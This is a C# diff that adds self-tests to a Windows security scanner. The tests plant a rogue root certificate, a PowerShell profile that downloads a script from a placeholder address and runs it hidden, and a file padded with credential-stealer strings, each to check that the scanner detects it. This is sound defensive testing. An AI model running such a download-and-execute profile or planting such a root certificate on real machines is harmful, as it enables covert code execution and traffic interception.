@@ -977,6 +977,94 @@ public static class SelfTest
             }
         });
 
+        await Run("Root certificates: Microsoft's list read; an added root is found and removed", async () =>
+        {
+            var program = RootCertificates.ProgramRoots();
+            var before = RootCertificates.Read();
+            var existing = RootCertificates.Check(before, program);
+            using var rsa = System.Security.Cryptography.RSA.Create(2048);
+            var req = new System.Security.Cryptography.X509Certificates.CertificateRequest("CN=Kovert Shield Self-Test Root", rsa,
+                System.Security.Cryptography.HashAlgorithmName.SHA256, System.Security.Cryptography.RSASignaturePadding.Pkcs1);
+            req.CertificateExtensions.Add(new System.Security.Cryptography.X509Certificates.X509BasicConstraintsExtension(true, false, 0, true));
+            using var cert = req.CreateSelfSigned(DateTimeOffset.UtcNow.AddDays(-1), DateTimeOffset.UtcNow.AddDays(30));
+            using var pub = System.Security.Cryptography.X509Certificates.X509CertificateLoader.LoadCertificate(cert.Export(System.Security.Cryptography.X509Certificates.X509ContentType.Cert));
+            using (var store = new System.Security.Cryptography.X509Certificates.X509Store(System.Security.Cryptography.X509Certificates.StoreName.Root, System.Security.Cryptography.X509Certificates.StoreLocation.LocalMachine))
+            {
+                store.Open(System.Security.Cryptography.X509Certificates.OpenFlags.ReadWrite);
+                store.Add(pub);
+            }
+            string? vaultId = null;
+            try
+            {
+                var f = RootCertificates.Check().FirstOrDefault(x => x.Key == "cert:root:" + pub.Thumbprint.ToLowerInvariant());
+                var r = f?.Fix is null ? FixResult.Fail("not found") : await f.Fix.Run(CancellationToken.None);
+                var gone = !RootCertificates.Read().Any(c => c.Thumbprint == pub.Thumbprint);
+                vaultId = RecoveryVault.List().FirstOrDefault(v => v.Label.Contains("Kovert Shield Self-Test Root"))?.Id;
+                var ok = program.Count > 100 && f is not null && f.Severity >= Severity.Low && r.Success && gone;
+                return (ok, $"Microsoft root program: {program.Count:N0} roots; this PC has {before.Count} roots in its stores, flagged: " +
+                            $"[{string.Join("; ", existing.Select(x => $"{x.Severity} {x.Title}"))}]; planted: {f?.Severity} \"{f?.Title}\"; removed: {r.Message}; gone {gone}");
+            }
+            finally
+            {
+                using var store = new System.Security.Cryptography.X509Certificates.X509Store(System.Security.Cryptography.X509Certificates.StoreName.Root, System.Security.Cryptography.X509Certificates.StoreLocation.LocalMachine);
+                store.Open(System.Security.Cryptography.X509Certificates.OpenFlags.ReadWrite);
+                foreach (var c in store.Certificates.Find(System.Security.Cryptography.X509Certificates.X509FindType.FindByThumbprint, pub.Thumbprint, false)) store.Remove(c);
+                if (vaultId is not null) RecoveryVault.Delete(vaultId);
+            }
+        });
+
+        await Run("PowerShell profiles: download-and-run profile flagged, prompt-tool profile left alone", async () =>
+        {
+            var docs = Path.Combine(KnownLocations.Temp, "kovert-docs-test");
+            var bad = Path.Combine(docs, "WindowsPowerShell", "Microsoft.PowerShell_profile.ps1");
+            var fine = Path.Combine(docs, "PowerShell", "Microsoft.PowerShell_profile.ps1");
+            Directory.CreateDirectory(Path.GetDirectoryName(bad)!);
+            Directory.CreateDirectory(Path.GetDirectoryName(fine)!);
+            try
+            {
+                await File.WriteAllTextAsync(bad, "# Kovert Shield self-test (harmless: the address is a documentation range)\r\n" +
+                    "Invoke-WebRequest -Uri http://198.51.100.9/p.ps1 -OutFile $env:TEMP\\kovert-p.ps1\r\nStart-Process powershell -WindowStyle Hidden -ArgumentList '-File', \"$env:TEMP\\kovert-p.ps1\"\r\n");
+                await File.WriteAllTextAsync(fine, "oh-my-posh init pwsh | Invoke-Expression\r\nImport-Module posh-git\r\n");
+                var ctx = new ScanContext(new ScanOptions { Mode = ScanMode.Custom, CustomPath = docs, UpdateDefinitions = false, VerifyWithDefender = false }, null, CancellationToken.None);
+                var found = Scanning.Modules.StartupModule.CheckPowerShellProfiles(ctx, docs);
+                var hit = found.FirstOrDefault(x => x.Location == bad);
+                var ok = hit is not null && hit.Severity >= Severity.High && !found.Any(x => x.Location == fine);
+                return (ok, $"flagged: {string.Join("; ", found.Select(x => $"{x.Severity} {x.Title} — {string.Join(" | ", x.Reasons)}"))}; prompt-tool profile flagged: {found.Any(x => x.Location == fine)}");
+            }
+            finally { try { Directory.Delete(docs, true); } catch { } }
+        });
+
+        await Run("Official open-source releases: an exact release file isn't flagged by heuristics", async () =>
+        {
+            var dir = Path.Combine(KnownLocations.Temp, "kovert-release-test");
+            Directory.CreateDirectory(dir);
+            var file = Path.Combine(dir, "ToolInstaller.exe");
+            try
+            {
+                // An unsigned copy of a Windows tool with stealer-like strings appended: scores high on its own.
+                File.Copy(Path.Combine(KnownLocations.System32, "where.exe"), file, true);
+                await File.AppendAllTextAsync(file, " discordapp Local Storage leveldb CryptUnprotectData Login Data Local State " +
+                    string.Join(" ", IndicatorCatalog.All.Where(x => x.Group is IndicatorGroup.Stealer or IndicatorGroup.Exfil).Select(x => x.Text).Take(6)));
+                var ctx = new ScanContext(new ScanOptions { Mode = ScanMode.Custom, CustomPath = dir, UpdateDefinitions = false, VerifyWithDefender = false }, null, CancellationToken.None);
+                var plain = new FileEvidence(file);
+                FileAnalyzer.Analyze(ctx, plain);
+                var before = FileAnalyzer.Score(plain);
+                var sha = PeAnalyzer.Sha256(file)!;
+                ReleaseIntel.AddForTest(sha, new OfficialRelease("Kovert Test Tool", "kovert/test-tool", "v1.0.0", "ToolInstaller.exe"));
+                var known = new FileEvidence(file);
+                FileAnalyzer.Analyze(ctx, known);
+                var after = FileAnalyzer.Score(known);
+                var reason = known.SignalsSnapshot().FirstOrDefault(s => s.Kind == SignalKind.OfficialRelease)?.Reason;
+                return (before >= 40 && after < 20 && reason is not null,
+                    $"score as an unknown file {before}, as the exact official release {after} ({reason}); official files listed: {ReleaseIntel.Count}");
+            }
+            finally
+            {
+                ReleaseIntel.ClearForTest();
+                try { Directory.Delete(dir, true); } catch { }
+            }
+        });
+
         await Run("Firewall: block a program's internet, then unblock it", async () =>
         {
             var exe = Path.Combine(AppPaths.Temp, "kovert-fwtest", "fwtest.exe");
